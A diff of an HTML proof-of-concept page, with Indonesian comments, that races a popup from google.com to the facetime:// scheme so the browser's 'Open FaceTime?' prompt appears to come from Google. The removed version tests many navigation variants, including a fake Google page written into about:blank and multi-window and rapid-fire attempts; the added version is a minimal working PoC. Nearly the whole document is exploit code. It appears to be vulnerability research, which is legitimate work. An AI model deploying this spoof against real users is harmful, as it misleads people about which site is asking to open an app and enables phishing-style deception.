@@ -2,157 +2,16 @@
 <html>
 <head>
 <meta charset="utf-8">
-<title>window.open FaceTime Race</title>
-<style>
-body { font-family: system-ui; background: #111; color: #eee; padding: 20px; }
-button { padding: 12px 24px; font-size: 15px; margin: 6px; cursor: pointer; background: #333; color: #fff; border: 1px solid #555; border-radius: 6px; }
-button:hover { background: #444; }
-#log { background: #1a1a1a; padding: 12px; margin-top: 16px; font-family: monospace; font-size: 12px; white-space: pre-wrap; max-height: 400px; overflow-y: auto; border: 1px solid #333; }
-h3 { color: #0af; }
-.note { color: #999; font-size: 13px; }
-</style>
+<title>PoC</title>
 </head>
 <body>
-<h2>window.open → Google → FaceTime Protocol Race</h2>
-<p class="note">Open google.com dulu, lalu race navigate ke facetime:// scheme.<br>
-Cek apakah prompt "Open FaceTime?" nunjukin google.com sebagai origin.</p>
-
-<h3>FaceTime scheme</h3>
-<button onclick="race('facetime://test@example.com', 2000)">facetime:// (2s)</button>
-<button onclick="race('facetime://test@example.com', 500)">facetime:// (500ms)</button>
-<button onclick="race('facetime://test@example.com', 5000)">facetime:// (5s)</button>
-
-<h3>Alternatif schemes</h3>
-<button onclick="race('mailto:test@example.com?subject=Test', 2000)">mailto: (2s)</button>
-<button onclick="race('tel:+1234567890', 2000)">tel: (2s)</button>
-<button onclick="race('sms:+1234567890', 2000)">sms: (2s)</button>
-
-<h3>Method variants — facetime://</h3>
-<button onclick="raceReplace(2000)">location.replace (2s)</button>
-<button onclick="raceAssign(2000)">location.assign (2s)</button>
-<button onclick="raceHref(2000)">location.href = (2s)</button>
-<button onclick="raceAnchor(2000)">anchor click (2s)</button>
-<button onclick="raceBlank(2000)">about:blank → write → facetime (2s)</button>
-<button onclick="raceMulti()">Multi-window fan-out</button>
-
-<h3>Rapid fire (stress test prompt UI)</h3>
-<button onclick="rapidFire(3)">3x rapid</button>
-<button onclick="rapidFire(5)">5x rapid</button>
-
-<div id="log"></div>
-
+<button onclick="go()">Click</button>
 <script>
-var TRUSTED = 'https://www.google.com';
-var CALC = 'facetime://test@example.com';
-
-function log(msg) {
-  var el = document.getElementById('log');
-  el.textContent += '[' + new Date().toISOString().slice(11,23) + '] ' + msg + '\n';
-  el.scrollTop = el.scrollHeight;
-}
-
-function race(scheme, delay) {
-  log('open ' + TRUSTED + ' → ' + delay + 'ms → ' + scheme);
-  var w = window.open(TRUSTED, '_blank');
-  if (!w) { log('BLOCKED: popup'); return; }
+function go() {
+  var w = window.open('https://www.google.com', '_blank');
   setTimeout(function() {
-    try { w.location = scheme; log('navigated → ' + scheme); }
-    catch(e) { log('error: ' + e.message); }
-  }, delay);
-}
-
-function raceReplace(delay) {
-  log('replace: open google → ' + delay + 'ms → facetime');
-  var w = window.open(TRUSTED, '_blank');
-  if (!w) { log('BLOCKED'); return; }
-  setTimeout(function() {
-    try { w.location.replace(CALC); log('replaced → facetime'); }
-    catch(e) { log('error: ' + e.message); }
-  }, delay);
-}
-
-function raceAssign(delay) {
-  log('assign: open google → ' + delay + 'ms → facetime');
-  var w = window.open(TRUSTED, '_blank');
-  if (!w) { log('BLOCKED'); return; }
-  setTimeout(function() {
-    try { w.location.assign(CALC); log('assigned → facetime'); }
-    catch(e) { log('error: ' + e.message); }
-  }, delay);
-}
-
-function raceHref(delay) {
-  log('href: open google → ' + delay + 'ms → facetime');
-  var w = window.open(TRUSTED, '_blank');
-  if (!w) { log('BLOCKED'); return; }
-  setTimeout(function() {
-    try { w.location.href = CALC; log('href → facetime'); }
-    catch(e) { log('error: ' + e.message); }
-  }, delay);
-}
-
-function raceAnchor(delay) {
-  var name = 'ft_' + Date.now();
-  log('anchor: target=' + name + ' → google → ' + delay + 'ms → facetime');
-  var a1 = document.createElement('a');
-  a1.href = TRUSTED; a1.target = name; a1.click();
-  setTimeout(function() {
-    var a2 = document.createElement('a');
-    a2.href = CALC; a2.target = name; a2.click();
-    log('anchor clicked → facetime');
-  }, delay);
-}
-
-function raceBlank(delay) {
-  log('blank: open about:blank → fake google → ' + delay + 'ms → facetime');
-  var w = window.open('about:blank', '_blank');
-  if (!w) { log('BLOCKED'); return; }
-  try {
-    w.document.write(
-      '<html><head><title>Google</title></head>' +
-      '<body style="background:#fff;padding:40px;font-family:arial">' +
-      '<img src="https://www.google.com/images/branding/googlelogo/2x/googlelogo_color_272x92dp.png" width="272">' +
-      '<p style="color:#333">Loading...</p></body></html>'
-    );
-    w.document.close();
-    log('wrote fake google content');
-  } catch(e) { log('write error: ' + e.message); }
-  setTimeout(function() {
-    try { w.location = CALC; log('navigated → facetime'); }
-    catch(e) { log('error: ' + e.message); }
-  }, delay);
-}
-
-function raceMulti() {
-  log('multi: 3 windows → google → 2s → all to facetime');
-  var wins = [];
-  for (var i = 0; i < 3; i++) {
-    var w = window.open(TRUSTED, '_blank');
-    if (w) wins.push(w);
-  }
-  log('opened ' + wins.length + ' windows');
-  setTimeout(function() {
-    wins.forEach(function(w, i) {
-      try { w.location = CALC; log('window ' + i + ' → facetime'); }
-      catch(e) { log('window ' + i + ' error: ' + e.message); }
-    });
+    w.location = 'facetime://test@example.com';
   }, 2000);
-}
-
-function rapidFire(count) {
-  log('rapid: ' + count + 'x open google → 100ms → facetime');
-  for (var i = 0; i < count; i++) {
-    (function(idx) {
-      setTimeout(function() {
-        var w = window.open(TRUSTED, '_blank');
-        if (!w) { log('rapid ' + idx + ': BLOCKED'); return; }
-        setTimeout(function() {
-          try { w.location = CALC; log('rapid ' + idx + ' → facetime'); }
-          catch(e) { log('rapid ' + idx + ' error: ' + e.message); }
-        }, 100);
-      }, idx * 300);
-    })(i);
-  }
 }
 </script>
 </body>
